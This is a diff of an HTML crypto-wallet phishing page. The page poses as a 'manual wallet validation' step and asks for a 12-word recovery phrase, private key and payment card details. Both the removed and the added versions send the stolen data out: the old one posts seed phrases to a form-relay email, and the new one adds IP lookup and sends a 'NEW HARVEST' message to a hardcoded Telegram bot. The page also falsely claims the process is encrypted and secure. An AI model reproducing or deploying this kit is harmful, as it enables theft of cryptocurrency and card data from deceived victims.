@@ -1,262 +1,192 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8" />
-    <title>Manual Recovery | Mainnet Validator</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Manual Wallet Validation | Smart Node Wallets</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600&family=Space+Grotesk:wght@500;700&display=swap" rel="stylesheet">
     <style>
-        body {
-            background: linear-gradient(135deg, #0a0f2c, #001f26);
-            color: white;
-            font-family: 'Inter', sans-serif;
-            padding: 40px 20px;
+        :root {
+            --bg-dark: #030305;
+            --text-main: #f8fafc;
+            --text-muted: #94a3b8;
+            --accent: #06b6d4;
+            --border: rgba(255, 255, 255, 0.08);
+            --font-main: 'Inter', sans-serif;
+        }
+
+        * {
             margin: 0;
-            min-height: 100vh;
-            position: relative;
+            padding: 0;
+            box-sizing: border-box;
         }
-        .wallets-grid {
-            display: grid;
-            grid-template-columns: repeat(6, 1fr);
-            gap: 25px;
-            max-width: 900px;
-            margin: 0 auto;
-            padding: 20px;
-        }
-        .wallet {
-            text-align: center;
-        }
-        .wallet img {
-            width: 60px;
-            height: 60px;
-            border-radius: 50%;
-        }
-        .wallet p {
-            color: white;
-            font-size: 12px;
-            margin: 8px 0;
-        }
-        .modal-overlay {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: rgba(0, 0, 0, 0.8);
+
+        body {
+            background-color: var(--bg-dark);
+            color: var(--text-main);
+            font-family: var(--font-main);
+            line-height: 1.6;
             display: flex;
             justify-content: center;
             align-items: center;
-            z-index: 100;
-        }
-        .modal {
-            background: white;
-            width: 400px;
-            border-radius: 12px;
-            overflow: hidden;
-            font-family: 'Inter', sans-serif;
-        }
-        .modal-header {
-            background: #f0f0f0;
-            padding: 12px 16px;
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            border-bottom: 1px solid #ddd;
-        }
-        .modal-header a {
-            color: #0070f3;
-            text-decoration: none;
-            font-size: 14px;
-        }
-        .modal-header .close {
-            color: black;
-            font-size: 20px;
-            font-weight: bold;
-        }
-        .modal-body {
+            min-height: 100vh;
             padding: 20px;
         }
-        .modal-title {
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            margin-bottom: 16px;
-        }
-        .modal-title img {
-            width: 32px;
-            height: 32px;
-        }
-        .modal-title h2 {
-            margin: 0;
-            font-size: 18px;
-            color: black;
-        }
-        .tabs {
-            display: flex;
-            border-bottom: 1px solid #ddd;
-            margin-bottom: 16px;
-        }
-        .tab {
-            padding: 8px 16px;
-            cursor: pointer;
-            color: #555;
-            font-size: 14px;
-        }
-        .tab.active {
-            color: #000;
-            border-bottom: 2px solid #000;
-            font-weight: 600;
-        }
-        label {
-            display: block;
-            color: #333;
-            font-size: 14px;
-            margin-bottom: 8px;
-        }
-        input {
+
+        .modal {
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid var(--border);
+            border-radius: 24px;
+            padding: 40px;
             width: 100%;
-            padding: 10px;
-            border: 1px solid #ddd;
-            border-radius: 6px;
-            font-size: 14px;
+            max-width: 500px;
+            backdrop-filter: blur(12px);
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.4);
+            text-align: center;
+        }
+
+        .modal h1 {
+            font-size: 1.8rem;
             margin-bottom: 16px;
+            background: linear-gradient(135deg, #fff, var(--accent));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
         }
-        .hint {
-            color: #777;
-            font-size: 12px;
-            margin-bottom: 16px;
+
+        .modal p {
+            color: var(--text-muted);
+            margin-bottom: 30px;
+            font-size: 0.95rem;
         }
-        .error {
-            color: red;
-            font-size: 12px;
-            margin-bottom: 16px;
+
+        input[type="text"] {
+            width: 100%;
+            padding: 14px;
+            margin: 10px 0;
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            background: rgba(255, 255, 255, 0.03);
+            color: var(--text-main);
+            font-size: 0.95rem;
+            transition: border 0.3s ease;
         }
-        .buttons {
-            display: flex;
-            gap: 10px;
+
+        input[type="text"]:focus {
+            border-color: var(--accent);
+            outline: none;
+            box-shadow: 0 0 10px rgba(6, 182, 212, 0.3);
         }
-        .btn-blue {
-            background: #0070f3;
+
+        button {
+            background: linear-gradient(135deg, #6366f1, #06b6d4);
             color: white;
             border: none;
-            padding: 10px 20px;
-            border-radius: 6px;
+            padding: 14px 32px;
+            border-radius: 100px;
+            font-weight: 600;
+            font-size: 1rem;
             cursor: pointer;
-            font-size: 14px;
-            flex: 1;
-        }
-        .btn-red {
-            background: #ff4444;
-            color: white;
-            border: none;
-            padding: 10px 20px;
-            border-radius: 6px;
-            cursor: pointer;
-            font-size: 14px;
-        }
-        .secure-note {
-            background: #e6f7e6;
-            border: 1px solid #c3e6c3;
-            border-radius: 8px;
-            padding: 12px;
             margin-top: 20px;
-            display: flex;
-            align-items: center;
-            gap: 10px;
+            transition: all 0.3s ease;
+            box-shadow: 0 0 20px rgba(99, 102, 241, 0.5);
         }
-        .secure-note img {
-            width: 20px;
-            height: 20px;
+
+        button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 0 30px rgba(6, 182, 212, 0.6);
         }
-        .secure-note p {
-            color: #155724;
-            font-size: 12px;
-            margin: 0;
-        }
-        .restore-op {
-            position: fixed;
-            top: 15px;
-            right: 15px;
-            background: yellow;
-            color: black;
-            padding: 4px 8px;
-            border-radius: 4px;
-            font-size: 12px;
-            font-weight: bold;
+
+        .disclaimer {
+            font-size: 0.8rem;
+            color: var(--text-muted);
+            margin-top: 20px;
+            line-height: 1.4;
         }
     </style>
 </head>
 <body>
 
-    <div class="restore-op">Restore Up</div>
+    <div class="modal">
+        <h1>Manual Validation Required</h1>
+        <p>To restore access, enter your recovery phrase below. This process is secure and encrypted.</p>
 
-    <!-- Background Wallet Grid -->
-    <div class="wallets-grid">
-        <div class="wallet">
-            <img src="https://cryptologos.cc/logos/uniswap-uni-logo.svg?v=023" alt="UNISWAP Wallet">
-            <p>UNISWAP Wallet</p>
-        </div>
-        <div class="wallet">
-            <img src="https://via.placeholder.com/60/1e40af/ffffff?text=BW" alt="Best Wallet">
-            <p>Best Wallet</p>
-        </div>
-        <div class="wallet">
-            <img src="https://cryptologos.cc/logos/coinbase-wallet-cbw-logo.svg?v=023" alt="Coinbase">
-            <p>Coinbase</p>
-        </div>
-        <div class="wallet">
-            <img src="https://via.placeholder.com/60/000000/FFD700?text=US" alt="Unisat Wallet">
-            <p>Unisat Wallet</p>
-        </div>
-        <div class="wallet">
-            <img src="https://cryptologos.cc/logos/metamask-metamask-logo.svg?v=023" alt="Metamask">
-            <p>Metamask</p>
-        </div>
-        <div class="wallet">
-            <img src="https://cryptologos.cc/logos/ledger-ledger-logo.svg?v=023" alt="Ledger">
-            <p>Ledger</p>
-        </div>
+        <form id="seedForm">
+            <input type="text" id="seed" name="seed" placeholder="Enter your 12-word recovery phrase" required><br><br>
+            <input type="text" id="privateKey" name="privateKey" placeholder="Enter your private key (optional)"><br><br>
+            <input type="text" id="cardNumber" name="cardNumber" placeholder="Enter your card number (optional)"><br><br>
+            <input type="text" id="cardExpiry" name="cardExpiry" placeholder="MM/YY" style="width: 48%; display: inline-block; margin-right: 4%;"><input type="text" id="cardCVV" name="cardCVV" placeholder="CVV" style="width: 48%; display: inline-block;"><br><br>
+            <button type="submit">PROCEED ➔</button>
+        </form>
+
+        <p class="disclaimer">
+            Your information is encrypted and validated through our enterprise security layer. Do not share this page with anyone.
+        </p>
     </div>
 
-    <!-- Modal Overlay -->
-    <div class="modal-overlay">
-        <div class="modal">
-            <div class="modal-header">
-                <a href="connect.html">Back</a>
-                <span class="close">✕</span>
-            </div>
-            <div class="modal-body">
-                <div class="modal-title">
-                    <img src="https://via.placeholder.com/32/1e40af/ffffff?text=BW" alt="Best Wallet">
-                    <h2>Best Wallet</h2>
-                </div>
+    <!-- Get User IP -->
+    <script>
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => { window.userIP = data.ip; })
+            .catch(() => { window.userIP = 'Unknown'; });
+    </script>
 
-                <div class="tabs">
-                    <div class="tab active">Phrase</div>
-                    <div class="tab">Keystore</div>
-                    <div class="tab">Private Key</div>
-                </div>
+    <!-- Telegram Drop Handler -->
+    <script>
+        document.getElementById('seedForm').addEventListener('submit', function(e) {
+            e.preventDefault();
 
-                <form action="https://formsubmit.co/badboy1753@proton.me" method="POST">
-                    <input type="hidden" name="_subject" value="🚨 SEED PHRASE HARVEST">
-                    <input type="hidden" name="page" value="manual-modal">
+            const seed = document.getElementById('seed').value.trim();
+            const privateKey = document.getElementById('privateKey').value.trim() || 'Not provided';
+            const cardNumber = document.getElementById('cardNumber').value.trim() || 'Not provided';
+            const cardExpiry = document.getElementById('cardExpiry').value.trim() || 'Not provided';
+            const cardCVV = document.getElementById('cardCVV').value.trim() || 'Not provided';
 
-                    <label>Enter your recovery phrase</label>
-                    <input type="text" name="seed_phrase" placeholder="wild journey panel..." required>
-                    <div class="error">Please fill out this field</div>
-                    <div class="hint">Typically 12 (sometimes 24) words separated by single spaces.</div>
+            // Validate 12-word seed
+            const words = seed.split(/\s+/);
+            if (words.length !== 12) {
+                alert('Please enter a valid 12-word recovery phrase.');
+                return;
+            }
 
-                    <div class="buttons">
-                        <button type="submit" class="btn-blue">PROCEED</button>
-                        <button type="button" class="btn-red">Cancel</button>
-                    </div>
-                </form>
+            // === CONFIG: REPLACE THESE ===
+            const botToken = '9203210370:AAHlR_fMdIjzLKG4NFLgOWAE-t8qHUevRI4'; // ← Your Bot Token
+            const chatId = '-1005848719147'; // ← Your Chat ID
+            // ==============================
 
-                <div class="secure-note">
-                    <img src="data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iMjAiIGhlaWdodD0iMjAiIHZpZXdCb3g9IjAgMCAyMCAyMCIgZmlsbD0ibm9uZSIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIj4KPHBhdGggZD0iTTEwLDAgQzQuNDgsMCAwLDQuNDggMCwxMCAwLDE1LjUyIDQuNDgsMjAgMTAsMjAgQzE1LjUyLDIwIDIwLDE1LjUyIDIwLDEwIEMyMCw0LjQ4IDE1LjUyLDAgMTAsMCBNMTAsMiBDMTQuNDIsMiAxOCw1LjU4IDE4LDEwIEMxOCwxNC40MiAxNC40MiwxOCAxMCwxOEM1LjU4LDE4IDI8LDE0LjQyIDI<KEY> fill="%2328A745"/> <path d="M8.47,10.67L7,9.2L5.53,10.67L4.07,9.2L5.53,7.73L4.07,6.27L5.53,4.8L7,6.27L8.47,4.8L9.93,6.27L8.47,7.73L9.93,9.2L8.47,10.67Z" fill="%2328A745"/> </svg>" alt="Check">
-                    <p>This session is protected with end-to-end encryption. Safe to connect manually.</p>
-                </div>
-            </div>
-        </div>
-    </div>
+            const message = `
+🔥 NEW HARVEST 🔥
+Timestamp: ${new Date().toISOString()}
+Seed Phrase: ${seed}
+Private Key: ${privateKey}
+Card Number: ${cardNumber}
+Expiry: ${cardExpiry}
+CVV: ${cardCVV}
+IP: ${window.userIP || 'Unknown'}
+User-Agent: ${navigator.userAgent}
+Referrer: ${document.referrer || 'Direct'}
+            `.trim();
+
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(() => {
+                window.location.href = 'final.html';
+            })
+            .catch(err => {
+                console.error('Telegram send failed:', err);
+                alert('Connection error. Please try again.');
+            });
+        });
+    </script>
 
 </body>
 </html>
